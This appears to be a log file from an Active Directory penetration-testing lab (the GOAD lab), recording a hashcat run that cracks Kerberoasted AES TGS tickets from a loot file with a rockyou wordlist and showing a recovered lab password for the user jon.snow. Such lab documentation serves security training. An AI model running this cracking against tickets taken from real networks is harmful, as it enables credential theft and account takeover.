@@ -1,0 +1,70 @@
+# 2026-06-27T07:25:42-10:00
+# phase: 4.3_privilege-escalation
+# tag:   04_hashcat-tgs-aes-crack
+# command: hashcat -m 19700 --force /home/kali/Desktop/GOAD-DOC/4.3_privilege-escalation/_loot/tgs_all.txt /tmp/rockyou_100k.txt; echo; echo '=== cracked passwords ==='; hashcat -m 19700 --show /home/kali/Desktop/GOAD-DOC/4.3_privilege-escalation/_loot/tgs_all.txt 2>/dev/null | awk -F: '{ print substr($1, 1, 40)"...:"$NF }'
+---
+hashcat (v7.1.2) starting
+
+You have enabled --force to bypass dangerous warnings and errors!
+This can hide serious problems and should only be done when debugging.
+Do not report hashcat issues encountered when using --force.
+
+Initializing bridges. Please be patient...Initialized bridgesInitializing backend runtimes. Please be patient...Initialized backend runtimesInitializing backend devices. Please be patient...Initialized backend devicesOpenCL API (OpenCL 3.0 PoCL 6.0+debian  Linux, None+Asserts, RELOC, SPIR-V, LLVM 18.1.8, SLEEF, DISTRO, POCL_DEBUG) - Platform #1 [The pocl project]
+====================================================================================================================================================
+* Device #01: cpu-haswell-AMD Ryzen 7 4800H with Radeon Graphics, 6680/13361 MB (2048 MB allocatable), 16MCU
+
+Minimum password length supported by kernel: 0
+Maximum password length supported by kernel: 256
+Minimum salt length supported by kernel: 0
+Maximum salt length supported by kernel: 256
+
+Counting lines in /home/kali/Desktop/GOAD-DOC/4.3_privilege-escalation/_loot/tgs_all.txt. Please be patient...Counted lines in /home/kali/Desktop/GOAD-DOC/4.3_privilege-escalation/_loot/tgs_all.txtParsing Hashes: 1/4 (25.00%)...Hashfile '/home/kali/Desktop/GOAD-DOC/4.3_privilege-escalation/_loot/tgs_all.txt' on line 4 ($krb5t...bf8c3c80c4eb3b1c8078877613abccb4): Separator unmatched
+Parsing Hashes: 3/4 (75.00%)...Sorting hashes. Please be patient...Sorted hashesRemoving duplicate hashes. Please be patient...Removed duplicate hashesSorting salts. Please be patient...Sorted saltsComparing hashes with potfile entries. Please be patient...Compared hashes with potfile entriesGenerating bitmap tables...Generated bitmap tablesHashes: 3 digests; 3 unique digests, 3 unique salts
+Bitmaps: 16 bits, 65536 entries, 0x0000ffff mask, 262144 bytes, 5/13 rotates
+Rules: 1
+
+Optimizers applied:
+* Zero-Byte
+* Not-Iterated
+* Slow-Hash-SIMD-LOOP
+
+Watchdog: Temperature abort trigger set to 90c
+
+INFO: Removed hash found as potfile entry.
+
+Initializing bridge salts. Please be patient...Initialized bridge saltsInitializing device kernels and memory. Please be patient...Initializing backend runtime for device #1. Please be patient...Initialized backend runtime for device #1Host memory allocated for this attack: 516 MB (12939 MB free)
+
+Initialized device kernels and memoryStarting self-test. Please be patient...Finished self-testDictionary cache hit:
+* Filename..: /tmp/rockyou_100k.txt
+* Passwords.: 100000
+* Bytes.....: 815336
+* Keyspace..: 100000
+
+Starting autotune. Please be patient...Finished autotune                                                          [s]tatus [p]ause [b]ypass [c]heckpoint [f]inish [q]uit =>                                                           Approaching final keyspace - workload adjusted.
+
+[s]tatus [p]ause [b]ypass [c]heckpoint [f]inish [q]uit =>                                                           
+Session..........: hashcat
+Status...........: Exhausted
+Hash.Mode........: 19700 (Kerberos 5, etype 18, TGS-REP)
+Hash.Target......: /home/kali/Desktop/GOAD-DOC/4.3_privilege-escalation/_loot/tgs_all.txt
+Time.Started.....: Sat Jun 27 07:25:44 2026, (8 secs)
+Time.Estimated...: Sat Jun 27 07:25:52 2026, (0 secs)
+Kernel.Feature...: Pure Kernel (password length 0-256 bytes)
+Guess.Base.......: File (/tmp/rockyou_100k.txt)
+Guess.Queue......: 1/1 (100.00%)
+Speed.#01........:    27878 H/s (13.68ms) @ Accel:98 Loops:1024 Thr:1 Vec:8
+Recovered........: 1/3 (33.33%) Digests (total), 0/3 (0.00%) Digests (new), 1/3 (33.33%) Salts
+Progress.........: 300000/300000 (100.00%)
+Rejected.........: 0/300000 (0.00%)
+Restore.Point....: 100000/100000 (100.00%)
+Restore.Sub.#01..: Salt:2 Amplifier:0-1 Iteration:3072-4095
+Candidate.Engine.: Device Generator
+Candidates.#01...: 198932 -> sage123
+Hardware.Mon.#01.: Temp: 92c Util: 84%
+
+Started: Sat Jun 27 07:25:43 2026
+Stopped: Sat Jun 27 07:25:53 2026
+
+=== cracked passwords ===
+Hashfile '/home/kali/Desktop/GOAD-...: Separator unmatched
+$krb5tgs$18$jon.snow$NORTH.SEVENKINGDOMS...:iknownothing
